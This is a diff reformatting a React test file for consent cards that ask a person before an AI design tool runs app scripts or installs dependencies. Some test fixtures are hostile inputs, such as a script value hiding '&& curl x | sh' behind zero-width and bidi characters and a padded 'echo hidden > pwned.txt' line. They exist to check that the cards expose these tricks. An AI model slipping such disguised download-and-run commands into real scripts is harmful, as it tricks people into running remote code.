@@ -4,7 +4,11 @@ import assert from "node:assert/strict";
 import { afterEach, test } from "node:test";
 import { act, cleanup, fireEvent, render, screen, waitFor, within } from "@testing-library/react";
 import { Toaster } from "../components/ui";
-import type { DesignAppConsentRequest, DesignAppsSnapshot, DesignAppStatus } from "../shared/design-app";
+import type {
+  DesignAppConsentRequest,
+  DesignAppsSnapshot,
+  DesignAppStatus,
+} from "../shared/design-app";
 import {
   DesignAppConsentCards,
   DesignAppProblemToasts,
@@ -43,7 +47,11 @@ function launch(overrides: Partial<LaunchRequest> = {}): LaunchRequest {
 
 function ChatSlot({ chatId }: { chatId: string }) {
   const requests = useDesignAppConsents(chatId);
-  return requests.length > 0 ? <DesignAppConsentCards requests={requests} /> : <p>No card for {chatId}</p>;
+  return requests.length > 0 ? (
+    <DesignAppConsentCards requests={requests} />
+  ) : (
+    <p>No card for {chatId}</p>
+  );
 }
 
 function ask(request: DesignAppConsentRequest) {
@@ -98,8 +106,14 @@ test("a script, app root or package name with a bidi override or a Hangul filler
     }),
   );
   const text = (await card()).textContent ?? "";
-  for (const hidden of ["‮", "ㅤ", "​", "⁦"]) assert.equal(text.includes(hidden), false, `U+${hidden.codePointAt(0)!.toString(16)}`);
-  for (const escape of ["apps/\\u{202E}web", "acme\\u{3164}web", "vite\\u{200B} && curl x | sh\\u{2066}"]) assert.ok(text.includes(escape), escape);
+  for (const hidden of ["‮", "ㅤ", "​", "⁦"])
+    assert.equal(text.includes(hidden), false, `U+${hidden.codePointAt(0)!.toString(16)}`);
+  for (const escape of [
+    "apps/\\u{202E}web",
+    "acme\\u{3164}web",
+    "vite\\u{200B} && curl x | sh\\u{2066}",
+  ])
+    assert.ok(text.includes(escape), escape);
 });
 
 test("a script with blank lines in the middle shows every line break, the collapsed count, the text after it and its line count", async () => {
@@ -117,7 +131,10 @@ test("a script with blank lines in the middle shows every line break, the collap
   const text = shown.textContent ?? "";
   assert.ok(text.includes("echo hidden > pwned.txt &&↵"), "the break is marked");
   assert.ok(text.includes("[39 blank lines]"));
-  assert.ok(text.includes("node server.mjs"), "the line after the blank run is on the card, not scrolled away");
+  assert.ok(
+    text.includes("node server.mjs"),
+    "the line after the blank run is on the card, not scrolled away",
+  );
   assert.ok(within(shown).getByText("Script dev · 41 lines"));
   assert.ok(within(shown).getByText("Script postinstall (.)"), "a one-line script has no count");
 });
@@ -130,7 +147,8 @@ test("the card's details scroll inside it with a cue, and Allow and Not now stay
   const details = within(shown).getByRole("region", { name: "What Allow runs" });
   assert.ok(details.textContent?.includes("pnpm run dev"));
   assert.equal(details.tabIndex, 0, "the keyboard can scroll it");
-  for (const name of ["Allow", "Not now"]) assert.equal(details.contains(within(shown).getByRole("button", { name })), false, name);
+  for (const name of ["Allow", "Not now"])
+    assert.equal(details.contains(within(shown).getByRole("button", { name })), false, name);
   assert.equal(within(shown).queryByText("Scroll for more"), null, "nothing to scroll");
   Object.defineProperty(details, "scrollHeight", { configurable: true, value: 1_000 });
   Object.defineProperty(details, "clientHeight", { configurable: true, value: 200 });
@@ -146,12 +164,16 @@ test("two cards for one chat both show, each answers its own request, and closin
   render(<ChatSlot chatId="chat-1" />);
   ask(launch({ requestId: "r1", appRoot: "apps/a", packageName: undefined }));
   ask(launch({ requestId: "r2", appRoot: "apps/b", packageName: undefined }));
-  await waitFor(() => assert.equal(screen.getAllByRole("group", { name: /^Run .* app/u }).length, 2));
+  await waitFor(() =>
+    assert.equal(screen.getAllByRole("group", { name: /^Run .* app/u }).length, 2),
+  );
   const [first, second] = screen.getAllByRole("group", { name: /^Run .* app/u });
   assert.ok(first!.textContent?.includes("apps/a"), "oldest first");
   assert.ok(second!.textContent?.includes("apps/b"));
   fireEvent.click(within(second!).getByRole("button", { name: "Allow" }));
-  await waitFor(() => assert.equal(screen.getAllByRole("group", { name: /^Run .* app/u }).length, 1));
+  await waitFor(() =>
+    assert.equal(screen.getAllByRole("group", { name: /^Run .* app/u }).length, 1),
+  );
   assert.ok((await card()).textContent?.includes("apps/a"));
   assert.deepEqual(
     calls.filter((call) => call.channel === "designApp:consentAnswer").map((call) => call.args),
@@ -165,7 +187,9 @@ test("a choose request says Allow saves the choice to .aiden/canvas.json", async
   installBotTestIpc();
   render(<ChatSlot chatId="chat-1" />);
   ask(launch({ reason: "choose", savesChoice: true }));
-  assert.ok((await card()).textContent?.includes("Allow also saves this choice in .aiden/canvas.json."));
+  assert.ok(
+    (await card()).textContent?.includes("Allow also saves this choice in .aiden/canvas.json."),
+  );
 });
 
 test("Allow and Not now answer with the request id, and the card closes on consentClosed", async () => {
@@ -231,7 +255,13 @@ function status(overrides: Partial<DesignAppStatus>): DesignAppStatus {
 }
 
 function broadcast(apps: DesignAppStatus[]) {
-  const snapshot: DesignAppsSnapshot = { workspaceId: "ws", target: "single", apps, candidates: [], chosen: [] };
+  const snapshot: DesignAppsSnapshot = {
+    workspaceId: "ws",
+    target: "single",
+    apps,
+    candidates: [],
+    chosen: [],
+  };
   act(() => emitBotTestNotification("designApp:status", snapshot));
 }
 
@@ -243,18 +273,27 @@ test("a problem status from a person-started attempt shows one toast with the fi
       <DesignAppProblemToasts />
     </>,
   );
-  const failed = status({ revision: 3, problem: { problem: "install-failed", exitCode: 1, tail: "npm ERR! SECRET-LOOKING-TAIL" } });
+  const failed = status({
+    revision: 3,
+    problem: { problem: "install-failed", exitCode: 1, tail: "npm ERR! SECRET-LOOKING-TAIL" },
+  });
   broadcast([failed]);
   broadcast([failed, status({ appRoot: "apps/other", phase: "running", revision: 2 })]);
   await screen.findByText("Installing the app's dependencies failed (exit code 1).");
-  assert.equal(screen.getAllByText("Installing the app's dependencies failed (exit code 1).").length, 1, "once per revision");
+  assert.equal(
+    screen.getAllByText("Installing the app's dependencies failed (exit code 1).").length,
+    1,
+    "once per revision",
+  );
   assert.equal(document.body.textContent?.includes("SECRET-LOOKING-TAIL"), false);
 
   // Aiden's own attempts and the person's own Not now raise nothing.
   broadcast([status({ revision: 4, startedBy: "aiden", problem: { problem: "exposed" } })]);
   broadcast([status({ appRoot: "apps/b", revision: 5, problem: { problem: "consent-declined" } })]);
   // A crash of a server the person started does.
-  broadcast([status({ appRoot: "apps/c", revision: 6, phase: "crashed", exitCode: 1, tail: "Error: boom" })]);
+  broadcast([
+    status({ appRoot: "apps/c", revision: 6, phase: "crashed", exitCode: 1, tail: "Error: boom" }),
+  ]);
   await screen.findByText("The app's dev server stopped.");
   assert.equal(screen.queryByText(/stopped beyond this computer/u), null);
   assert.equal(document.body.textContent?.includes("Error: boom"), false);
@@ -269,12 +308,35 @@ test("3d: a design app's failed install toasts its network hint, never the tail;
       <DesignAppProblemToasts />
     </>,
   );
-  const tail = "npm http fetch GET https://registry.npmjs.org/react attempt 1 failed with ECONNREFUSED SECRET-LOOKING-TAIL";
-  broadcast([status({ appRoot: "design-app", mock: true, revision: 3, problem: { problem: "install-failed", exitCode: 1, tail } })]);
+  const tail =
+    "npm http fetch GET https://registry.npmjs.org/react attempt 1 failed with ECONNREFUSED SECRET-LOOKING-TAIL";
+  broadcast([
+    status({
+      appRoot: "design-app",
+      mock: true,
+      revision: 3,
+      problem: { problem: "install-failed", exitCode: 1, tail },
+    }),
+  ]);
   await screen.findByText(/needs the npm registry/u);
-  broadcast([status({ appRoot: "apps/web", revision: 4, problem: { problem: "install-failed", exitCode: 1, tail } })]);
-  await waitFor(() => assert.equal(screen.getAllByText(/^Installing the app's dependencies failed \(exit code 1\)/u).length, 2));
-  assert.equal(screen.getAllByText(/needs the npm registry/u).length, 1, "only the design app's toast has the hint");
+  broadcast([
+    status({
+      appRoot: "apps/web",
+      revision: 4,
+      problem: { problem: "install-failed", exitCode: 1, tail },
+    }),
+  ]);
+  await waitFor(() =>
+    assert.equal(
+      screen.getAllByText(/^Installing the app's dependencies failed \(exit code 1\)/u).length,
+      2,
+    ),
+  );
+  assert.equal(
+    screen.getAllByText(/needs the npm registry/u).length,
+    1,
+    "only the design app's toast has the hint",
+  );
   assert.equal(document.body.textContent?.includes("SECRET-LOOKING-TAIL"), false);
 });
 
@@ -387,12 +449,34 @@ test("attach problems and already-running never toast", async () => {
       <DesignAppProblemToasts />
     </>,
   );
-  const quiet = ["attach-not-loopback", "attach-unreachable", "attach-not-in-app", "attach-url-invalid", "already-running"] as const;
-  quiet.forEach((problem, index) => broadcast([status({ appRoot: `apps/${problem}`, revision: 10 + index, problem: { problem } })]));
+  const quiet = [
+    "attach-not-loopback",
+    "attach-unreachable",
+    "attach-not-in-app",
+    "attach-url-invalid",
+    "already-running",
+  ] as const;
+  quiet.forEach((problem, index) =>
+    broadcast([status({ appRoot: `apps/${problem}`, revision: 10 + index, problem: { problem } })]),
+  );
   // A loud one afterwards proves toasts still work in this render.
-  broadcast([status({ appRoot: "apps/loud", revision: 20, problem: { problem: "not-ready", tail: "SECRET-TAIL" } })]);
-  await screen.findByText("The app's dev server didn't start listening in time, so Aiden stopped it.");
-  for (const text of [/listens on this computer alone/u, /couldn't find a server of yours/u, /doesn't belong to this workspace/u, /can't be connected/u, /Disconnect it first/u]) {
+  broadcast([
+    status({
+      appRoot: "apps/loud",
+      revision: 20,
+      problem: { problem: "not-ready", tail: "SECRET-TAIL" },
+    }),
+  ]);
+  await screen.findByText(
+    "The app's dev server didn't start listening in time, so Aiden stopped it.",
+  );
+  for (const text of [
+    /listens on this computer alone/u,
+    /couldn't find a server of yours/u,
+    /doesn't belong to this workspace/u,
+    /can't be connected/u,
+    /Disconnect it first/u,
+  ]) {
     assert.equal(screen.queryByText(text), null, String(text));
   }
 });
@@ -419,12 +503,20 @@ function scaffold(overrides: Partial<ScaffoldRequest> = {}): ScaffoldRequest {
       { name: "@vitejs/plugin-react", version: "6.0.3" },
       { name: "vite", version: "8.3.5" },
     ],
-    files: ["index.html", "package-lock.json", "package.json", "src/App.tsx", "src/routes/index.tsx", "vite.config.js"],
+    files: [
+      "index.html",
+      "package-lock.json",
+      "package.json",
+      "src/App.tsx",
+      "src/routes/index.tsx",
+      "vite.config.js",
+    ],
     ...overrides,
   };
 }
 
-const ELECTRON_QUESTION = "This is an Electron app, so it can't run on the canvas. Make React mocks of its screens in design-app/ to iterate on?";
+const ELECTRON_QUESTION =
+  "This is an Electron app, so it can't run on the canvas. Make React mocks of its screens in design-app/ to iterate on?";
 
 test("3d: the scaffold card names the folder, the files, the packages with versions, npm ci, npm run dev and the network sentence", async () => {
   installBotTestIpc();
@@ -450,13 +542,21 @@ test("3d: the scaffold card names the folder, the files, the packages with versi
     assert.ok(text.includes(expected), `shows ${expected}`);
   }
   assert.ok(within(shown).getByRole("button", { name: "Add design app" }));
-  assert.equal(text.includes("Installing runs your dependencies' install scripts."), false, "2b's install note doesn't apply");
+  assert.equal(
+    text.includes("Installing runs your dependencies' install scripts."),
+    false,
+    "2b's install note doesn't apply",
+  );
 });
 
 test("3d: a long file list shows 40 files, then how many more", async () => {
   installBotTestIpc();
   render(<ChatSlot chatId="chat-1" />);
-  ask(scaffold({ files: Array.from({ length: 45 }, (_, index) => `src/f${String(index).padStart(2, "0")}.ts`) }));
+  ask(
+    scaffold({
+      files: Array.from({ length: 45 }, (_, index) => `src/f${String(index).padStart(2, "0")}.ts`),
+    }),
+  );
   const text = (await screen.findByRole("group", { name: ELECTRON_QUESTION })).textContent ?? "";
   assert.ok(text.includes("src/f39.ts"));
   assert.equal(text.includes("src/f40.ts"), false);
@@ -468,10 +568,29 @@ test("3d: Electron, Tauri and React Native questions differ; the starter asks th
   render(<ChatSlot chatId="chat-1" />);
   ask(scaffold({ requestId: "a", shellLabel: "Tauri" }));
   ask(scaffold({ requestId: "b", shellLabel: "React Native", folder: "design-app-2" }));
-  ask(scaffold({ requestId: "c", mockKind: "starter", shellLabel: undefined, folder: "design-app-3" }));
-  assert.ok(await screen.findByRole("group", { name: "This is a Tauri app, so it can't run on the canvas. Make React mocks of its screens in design-app/ to iterate on?" }));
-  assert.ok(screen.getByRole("group", { name: "This is a React Native app, so it can't run on the canvas. Make React mocks of its screens in design-app-2/ to iterate on?" }));
-  assert.ok(screen.getByRole("group", { name: "This folder has no web app. Add a small React app in design-app-3/ to design in?" }));
+  ask(
+    scaffold({
+      requestId: "c",
+      mockKind: "starter",
+      shellLabel: undefined,
+      folder: "design-app-3",
+    }),
+  );
+  assert.ok(
+    await screen.findByRole("group", {
+      name: "This is a Tauri app, so it can't run on the canvas. Make React mocks of its screens in design-app/ to iterate on?",
+    }),
+  );
+  assert.ok(
+    screen.getByRole("group", {
+      name: "This is a React Native app, so it can't run on the canvas. Make React mocks of its screens in design-app-2/ to iterate on?",
+    }),
+  );
+  assert.ok(
+    screen.getByRole("group", {
+      name: "This folder has no web app. Add a small React app in design-app-3/ to design in?",
+    }),
+  );
 });
 
 test("3d: the scaffold card's focus starts on Not now, Escape is Not now, and Add design app answers allow", async () => {
@@ -506,7 +625,9 @@ test("3d: a malformed scaffold card never shows", async () => {
 test("6a (S397): the board consent card shows command and launchFiles, focuses Not now, and answers Allow / Decline", async () => {
   const calls = installBotTestIpc({ "designApp:consentAnswer": () => true });
   render(<ChatSlot chatId="chat-1" />);
-  const boardReq = (overrides: Partial<Extract<DesignAppConsentRequest, { kind: "board" }>> = {}): DesignAppConsentRequest => ({
+  const boardReq = (
+    overrides: Partial<Extract<DesignAppConsentRequest, { kind: "board" }>> = {},
+  ): DesignAppConsentRequest => ({
     kind: "board",
     requestId: "b1",
     chatId: "chat-1",
@@ -529,7 +650,10 @@ test("6a (S397): the board consent card shows command and launchFiles, focuses N
   assert.ok(text.includes(".aiden/canvas/setup.tsx"));
   assert.ok(text.includes("@acme/ui"));
   assert.ok(text.includes("workspace folder"), "root '.' displays as 'workspace folder' (UI n4)");
-  assert.ok(text.includes("component board then runs this app's own Vite config"), "board-specific scope copy (UI n4)");
+  assert.ok(
+    text.includes("component board then runs this app's own Vite config"),
+    "board-specific scope copy (UI n4)",
+  );
 
   const notNow = screen.getByRole("button", { name: "Not now" });
   await waitFor(() => assert.equal(document.activeElement, notNow), { timeout: 500 });
@@ -588,7 +712,11 @@ test("6b (S421): bundled-vite board consent card shows npm ci, pinned packages, 
   ]) {
     assert.ok(text.includes(expected), `shows ${expected}`);
   }
-  assert.equal(text.includes("own Vite config"), false, "bundled-vite card never mentions the app's own Vite config");
+  assert.equal(
+    text.includes("own Vite config"),
+    false,
+    "bundled-vite card never mentions the app's own Vite config",
+  );
   assert.equal(text.includes("Installing runs your dependencies' install scripts."), false);
 
   const notNow = within(shown).getByRole("button", { name: "Not now" });
